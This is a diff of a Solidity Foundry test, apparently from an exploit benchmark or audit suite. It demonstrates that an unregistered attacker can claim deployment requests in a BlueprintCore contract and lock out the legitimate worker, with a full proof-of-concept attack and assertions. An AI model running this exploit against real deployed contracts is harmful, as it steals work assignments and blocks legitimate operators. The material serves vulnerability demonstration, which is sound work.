@@ -1,56 +1,53 @@
 // SPDX-License-Identifier: UNLICENSED
 pragma solidity ^0.8.26;
+
 import "./ExhibitHarness.sol";
 
 contract Exploit_149_L06_r1 is ExhibitHarness {
-    function _newRequest(bytes32 projId) internal returns (bytes32 reqId) {
-        vm.prank(address(0xBEEF)); // normal user
-        reqId = blueprint.createProjectIDAndDeploymentRequest(projId, "proposal", "https://server");
+    address internal constant ATTACKER = address(0xBEEF);
+    address internal constant LEGIT_WORKER = address(0xCAFE);
+
+    function _createRequest(bytes32 pid) internal returns (bytes32) {
+        return blueprint.createProjectIDAndDeploymentRequest(pid, "base64Proposal", "https://server.example");
     }
 
     function exploit() internal override {
         _impact("token_decimals", 18);
-        _impact("cond_front_run", 1);
 
-        // legitimate worker registers
-        vm.prank(workerAddress);
-        blueprint.setWorkerPublicKey("legit-pubkey");
+        bytes32 project1 = bytes32(uint256(1));
+        bytes32 project2 = bytes32(uint256(2));
 
-        // --- probe before attack: worker claims a fresh request ---
-        bytes32 proj1 = bytes32(uint256(1));
-        bytes32 req1 = _newRequest(proj1);
-        vm.startPrank(workerAddress);
+        bytes32 request1 = _createRequest(project1);
+        bytes32 request2 = _createRequest(project2);
+
+        vm.prank(LEGIT_WORKER);
+        blueprint.setWorkerPublicKey(hex"1234");
+
+        // Before the attack, a legitimate registered worker can claim a fresh request.
+        vm.prank(LEGIT_WORKER);
         bool okBefore = _probe(
-            "workerClaimDeployment",
+            "legitWorkerSubmitDeploymentRequest",
             address(blueprint),
-            abi.encodeCall(BlueprintCore.submitDeploymentRequest, (proj1, req1))
+            abi.encodeCall(blueprint.submitDeploymentRequest, (project2, request2))
         );
-        vm.stopPrank();
-        assertTrue(okBefore, "worker could not claim before attack");
+        assertTrue(okBefore, "legitimate worker could not claim before attack");
 
-        // --- attack: unregistered attacker self-registers and front-runs the claim ---
-        address attacker = address(0xEV1L);
-        bytes32 proj2 = bytes32(uint256(2));
-        bytes32 req2 = _newRequest(proj2);
+        // Unregistered attacker claims the other fresh request first.
+        vm.prank(ATTACKER);
+        blueprint.submitDeploymentRequest(project1, request1);
 
-        vm.startPrank(attacker);
-        blueprint.setWorkerPublicKey("evil-pubkey");
-        blueprint.submitDeploymentRequest(proj2, req2);
-        vm.stopPrank();
+        (BlueprintCore.Status status, address assignedWorker) =
+            blueprint.requestDeploymentStatus(request1);
+        assertEq(uint256(status), uint256(BlueprintCore.Status.Pickup), "attacker did not claim request");
+        assertEq(assignedWorker, ATTACKER, "attacker not assigned as worker");
 
-        // attacker is now assigned worker
-        (, address assigned) = blueprint.requestDeploymentStatus(req2);
-        assertEq(assigned, attacker, "attacker not assigned as worker");
-
-        // --- probe after attack: same legitimate operation now fails ---
-        vm.startPrank(workerAddress);
+        // After the attack, the legitimate worker cannot claim the fresh request.
+        vm.prank(LEGIT_WORKER);
         bool okAfter = _probe(
-            "workerClaimDeployment",
+            "legitWorkerSubmitDeploymentRequest",
             address(blueprint),
-            abi.encodeCall(BlueprintCore.submitDeploymentRequest, (proj2, req2))
+            abi.encodeCall(blueprint.submitDeploymentRequest, (project1, request1))
         );
-        vm.stopPrank();
-        assertFalse(okAfter, "legitimate worker still able to claim");
+        assertFalse(okAfter, "legitimate worker was still able to claim attacked request");
     }
 }
-```
